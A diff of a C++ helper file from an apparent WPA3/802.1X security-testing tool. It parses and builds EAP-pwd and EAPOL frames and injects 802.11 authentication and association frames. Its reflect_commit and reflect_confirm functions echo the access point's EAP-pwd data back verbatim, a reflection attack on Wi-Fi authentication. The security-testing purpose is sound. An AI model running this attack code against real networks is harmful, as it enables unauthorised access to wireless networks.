@@ -1,24 +1,19 @@
 #include "attacks/enterprise/eap_helper.h"
-
 #include <chrono>
 #include <tins/llc.h>
 #include <tins/rawpdu.h>
-
 #include "attacks/components/sniffer_helper.h"
 #include "attacks/enterprise/eap_defs.h"
 #include "attacks/mc_mitm/MonitorSocket.h"
 #include "attacks/sae_helper.h"
 #include "logger/log.h"
 #include "net_parser/dot11_defs.h"
-
 namespace wpa3_tester::eap_helper {
 using namespace std;
 using namespace chrono;
 using namespace Tins;
 using namespace wpa3_tester::eap;
-
 // EAP-pwd https://datatracker.ietf.org/doc/html/rfc5931
-
 // EAPOL byte layout (after SNAP has been stripped):
 //   [0]   EAPOL version
 //   [1]   EAPOL type (0x00 = EAP packet)
@@ -31,7 +26,6 @@ using namespace wpa3_tester::eap;
 //   [8]   EAP type      (1=Identity  52=PWD)
 //   [9]   PWD-Exch byte (L(Length included)|M|(more fragments)|opcode) - only when type=52
 //   [10+] PWD data (if L bit set: [10-11]=total_length first)
-
 //  Standard EAP-pwd
 // +--------+                                     +--------+
 // |        |                  EAP-pwd-ID/Request |        |
@@ -56,26 +50,21 @@ using namespace wpa3_tester::eap;
 // |        |<------------------------------------|        |
 // +--------+                                     +--------+
 //	   Figure 2: A Successful EAP-pwd Exchange
-
-
 optional<EapPwdFrame> parse_eap_pwd(const frame_raw_t &eapol) {
 	if(eapol.size() <= PWD_EXCH_OFF) return nullopt;
 	if(eapol[EAPOL_TYPE_OFF] != EAPOL_EAP) return nullopt;
 	if(eapol[EAPOL_HDR_SIZE] != CODE_REQUEST) return nullopt;
 	if(eapol[EAP_TYPE_OFF] != TYPE_PWD) return nullopt;
-
 	EapPwdFrame f;
 	f.eap_id = eapol[EAPOL_HDR_SIZE + 1];
 	const uint8_t exch = eapol[PWD_EXCH_OFF];
 	f.opcode = static_cast<PwdOpcode>(exch & PWD_OPCODE_MASK);
 	const bool L_bit = exch >> PWD_L_BIT & 1;
-
 	const size_t data_start = L_bit ? PWD_DATA_OFF + 2 : PWD_DATA_OFF;
 	if(eapol.size() < data_start) return nullopt;
 	f.pwd_data.assign(eapol.begin() + static_cast<ptrdiff_t>(data_start), eapol.end());
 	return f;
 }
-
 bool is_identity_request(const frame_raw_t &eapol, uint8_t &out_eap_id) {
 	if(eapol.size() < EAP_TYPE_OFF + 1) return false;
 	if(eapol[EAPOL_TYPE_OFF] != EAPOL_EAP) return false;
@@ -84,18 +73,15 @@ bool is_identity_request(const frame_raw_t &eapol, uint8_t &out_eap_id) {
 	out_eap_id = eapol[EAPOL_HDR_SIZE + 1];
 	return true;
 }
-
 bool is_eap_success(const frame_raw_t &eapol) {
 	if(eapol.size() < EAPOL_HDR_SIZE + EAP_HDR_SIZE) return false;
 	if(eapol[EAPOL_TYPE_OFF] != EAPOL_EAP) return false;
 	return eapol[EAPOL_HDR_SIZE] == CODE_SUCCESS;
 }
-
 static frame_raw_t build_eapol_eap(const uint8_t eap_id, const vector<uint8_t> &eap_body) {
 	// eap_body = everything after code/id/length (type byte onwards)
 	const auto eap_len = static_cast<uint16_t>(EAP_HDR_SIZE + eap_body.size());
 	const uint16_t eapol_len = eap_len;
-
 	frame_raw_t out;
 	out.reserve(EAPOL_HDR_SIZE + eap_len);
 	out.push_back(EAPOL_VERSION);
@@ -109,14 +95,12 @@ static frame_raw_t build_eapol_eap(const uint8_t eap_id, const vector<uint8_t> &
 	out.insert(out.end(), eap_body.begin(), eap_body.end());
 	return out;
 }
-
 frame_raw_t build_identity_response(const uint8_t eap_id, const string_view identity) {
 	vector<uint8_t> body;
 	body.push_back(TYPE_IDENTITY);
 	body.insert(body.end(), identity.begin(), identity.end());
 	return build_eapol_eap(eap_id, body);
 }
-
 frame_raw_t build_pwd_id_response(const EapPwdFrame &request, const string_view peer_identity) {
 	// PWD-ID data: Group(2) + RF(1) + PRF(1) + Token(4) + Prep(1) = 9 bytes fixed prefix
 	vector<uint8_t> body;
@@ -129,7 +113,6 @@ frame_raw_t build_pwd_id_response(const EapPwdFrame &request, const string_view 
 	body.insert(body.end(), peer_identity.begin(), peer_identity.end());
 	return build_eapol_eap(request.eap_id, body);
 }
-
 // shared helper for commit and confirm: both just flip code to Response, keep data.
 static frame_raw_t reflect_pwd_frame(const EapPwdFrame &request, const uint8_t opcode) {
 	vector<uint8_t> body;
@@ -138,17 +121,14 @@ static frame_raw_t reflect_pwd_frame(const EapPwdFrame &request, const uint8_t o
 	body.insert(body.end(), request.pwd_data.begin(), request.pwd_data.end());
 	return build_eapol_eap(request.eap_id, body);
 }
-
 frame_raw_t reflect_commit(const EapPwdFrame &request) {
 	// group 19 (P-256): scalar(32) + element(64) = 96 bytes - just reflect verbatim
 	return reflect_pwd_frame(request, PWD_OPCODE_COMMIT);
 }
-
 frame_raw_t reflect_confirm(const EapPwdFrame &request) {
 	// group 19: confirm(32) - reflect verbatim
 	return reflect_pwd_frame(request, PWD_OPCODE_CONFIRM);
 }
-
 bool send_eap_normal_EAP(EAP_Att &eap_att) {
 	// EAP-Identity
 	uint8_t eap_id = 0;
@@ -161,7 +141,6 @@ bool send_eap_normal_EAP(EAP_Att &eap_att) {
 	send_eapol(eap_att, build_identity_response(eap_id, eap_att.identity));
 	return false;
 }
-
 bool send_eap_normal_EAP_pwd_ID(EAP_Att &eap_att) {
 	// PWD-ID
 	optional<EapPwdFrame> frame;
@@ -173,7 +152,6 @@ bool send_eap_normal_EAP_pwd_ID(EAP_Att &eap_att) {
 	send_eapol(eap_att, build_pwd_id_response(*frame, eap_att.identity));
 	return false;
 }
-
 bool eap_pwd_wait_for_success(EAP_Att &eap_att) {
 	// wait for EAP-Success after confirm
 	const auto eapol = wait_eapol(eap_att, false);
@@ -188,23 +166,18 @@ bool eap_pwd_wait_for_success(EAP_Att &eap_att) {
 	log(LogLevel::WARNING, "EAP ended without EAP-Success");
 	return false;
 }
-
 bool do_auth(EAP_Att &eap_att) {
 	Dot11Authentication auth(eap_att.ap_mac, eap_att.att_mac);
 	auth.addr3(eap_att.ap_mac);
 	auth.auth_algorithm(dot11::AUTH_ALG_OPEN);
 	auth.auth_seq_number(dot11::AUTH_SEQ_REQ);
 	auth.status_code(dot11::STATUS_SUCCESS);
-
 	const auto deadline = steady_clock::now() + eap_att.timeout;
-
 	while(steady_clock::now() < deadline) {
 		if(g_interrupted) throw interrupted_err("do_auth loop");
-
 		RadioTap rt{};
 		rt.inner_pdu(auth);
 		eap_att.sock.send(rt, eap_att.channel);
-
 		optional<bool> result;
 		const auto start_time = steady_clock::now();
 		const auto r = components::poll_sniffer<bool>(
@@ -226,16 +199,13 @@ bool do_auth(EAP_Att &eap_att) {
 				return true;
 			});
 		eap_att.decrease_timeout(start_time);
-
 		if(holds_alternative<StopReason>(r) && get<StopReason>(r) == StopReason::Interrupted) return false;
 		if(result.has_value()) return *result;
 	}
 	log(LogLevel::WARNING, "Auth timeout");
 	return false;
 }
-
 bool do_assoc(EAP_Att &eap_att) {
-
 	Dot11AssocRequest assoc(eap_att.ap_mac, eap_att.att_mac);
 	assoc.addr3(eap_att.ap_mac);
 	assoc.capabilities().ess(true);
@@ -247,7 +217,6 @@ bool do_assoc(EAP_Att &eap_att) {
 		reinterpret_cast<const uint8_t *>(eap_att.ssid.data()) });
 	static const uint8_t rates[] = { 0x82, 0x84, 0x8b, 0x96, 0x24, 0x30, 0x48, 0x6c };
 	assoc.add_option({ Dot11::SUPPORTED_RATES, sizeof(rates), rates });
-
 	// RSN IE for WPA2 / 802.1X (AKM=1, pairwise=CCMP, group=CCMP)
 	static const auto rsn_bytes = [] {
 		RSNInformation rsn;
@@ -257,14 +226,11 @@ bool do_assoc(EAP_Att &eap_att) {
 		return rsn.serialize();
 	}();
 	assoc.add_option({ Dot11::RSN, static_cast<uint32_t>(rsn_bytes.size()), rsn_bytes.data() });
-
 	pcap_t *handle = eap_att.sock.get_pcap_handle();
 	const auto deadline = steady_clock::now() + eap_att.timeout;
-
 	while(steady_clock::now() < deadline) {
 		if(g_interrupted) throw interrupted_err("do_assoc loop");
 		eap_att.sock.send(assoc, eap_att.channel);
-
 		optional<bool> result;
 		const auto start_time = steady_clock::now();
 		const auto r =
@@ -283,7 +249,6 @@ bool do_assoc(EAP_Att &eap_att) {
 				return true;
 			});
 		eap_att.decrease_timeout(start_time);
-
 		if(holds_alternative<StopReason>(r) && get<StopReason>(r) == StopReason::Interrupted) return false;
 		if(result.has_value()) return *result;
 		// poll_sniffer timed out -> retransmit
@@ -291,58 +256,46 @@ bool do_assoc(EAP_Att &eap_att) {
 	log(LogLevel::WARNING, "Assoc timeout");
 	return false;
 }
-
 void send_eapol(const EAP_Att &eap_att, const frame_raw_t &eapol) {
 	// SNAP OUI(3) + EtherType(2)
 	vector<uint8_t> snap_eapol = { 0x00, 0x00, 0x00, eap::ETHERTYPE_EAPOL_HI, eap::ETHERTYPE_EAPOL_LO };
 	snap_eapol.insert(snap_eapol.end(), eapol.begin(), eapol.end());
-
 	LLC llc(0xAA, 0xAA);
 	llc.inner_pdu(RawPDU(snap_eapol));
 	llc.type(LLC::UNNUMBERED);
 	llc.modifier_function(LLC::UI);
-
 	Dot11Data dot11(eap_att.ap_mac, eap_att.att_mac);
 	dot11.addr3(eap_att.ap_mac);
 	dot11.to_ds(1);
 	dot11.from_ds(0);
 	dot11.inner_pdu(llc);
-
 	eap_att.sock.send(dot11, eap_att.channel);
 }
-
 vector<uint8_t> extract_eapol(const frame_raw_t &p, const HWAddress<6> &our_mac) {
 	const uint16_t rt_len = radiotap::get_rt_len(p);
 	if(!rt_len) return {};
-
 	if(components::radiotap_bad_fcs(p, rt_len)) return {};
-
 	// FC byte 0: bits 3-2 = type, must be 0b10 (data); bit 7 = QoS subtype flag
 	if(p.size() <= rt_len + 1u) return {};
 	const uint8_t fc0 = p[rt_len];
 	if((fc0 >> dot11::FC_TYPE_SHIFT & dot11::FC_TYPE_MASK) != dot11::TYPE_DATA) return {};
-
 	// addr1 = FC(2) + Duration(2) = offset 4 inside dot11 header
-	if(p.size() < rt_len + dot11::ADDR1_END) return {};
+	if(p.size() < rt_len + offsetof(dot11::MgmtHdr, addr2)) return {};
 	const HWAddress<6> addr1(p.data() + rt_len + 4);
 	if(addr1 != our_mac && addr1 != HWAddress<6>::broadcast) return {};
-
 	// QoS Data (subtype bit 7 set) adds 2-byte QoS Control field
-	const size_t dot11_hdr = fc0 & dot11::FC_QOS_BIT ? dot11::QOS_DATA_HDR_SIZE : dot11::MGMT_HDR_SIZE;
-
+	const size_t dot11_hdr = fc0 & dot11::FC_QOS_BIT ? dot11::QOS_DATA_HDR_SIZE : sizeof(dot11::MgmtHdr);
 	// LLC+SNAP: AA AA 03 | OUI(3) | EtherType(2) = 8 bytes total
 	const size_t llc_off = rt_len + dot11_hdr;
 	if(p.size() < llc_off + LLC_SNAP_SIZE) return {};
 	if(p[llc_off] != LLC_SNAP_DSAP || p[llc_off + 1] != LLC_SNAP_DSAP || p[llc_off + 2] != LLC_SNAP_CTRL) return {};
 	if(p[llc_off + SNAP_ETYPE_OFF] != ETHERTYPE_EAPOL_HI || p[llc_off + SNAP_ETYPE_OFF + 1] != ETHERTYPE_EAPOL_LO) return {};
-
 	// EAPOL: version(1) + type(1) + length(2) + body; use length field to trim
 	const size_t eapol_off = llc_off + LLC_SNAP_SIZE;
 	if(p.size() < eapol_off + EAPOL_HDR_SIZE) return {};
 	const uint16_t body_len = (static_cast<uint16_t>(p[eapol_off + EAPOL_LEN_OFF]) << 8) | p[eapol_off + EAPOL_LEN_OFF + 1];
 	const size_t eapol_end = eapol_off + EAPOL_HDR_SIZE + body_len;
 	if(eapol_end > p.size()) return {};
-
 	return { p.begin() + static_cast<ptrdiff_t>(eapol_off), p.begin() + static_cast<ptrdiff_t>(eapol_end) };
 }
 }
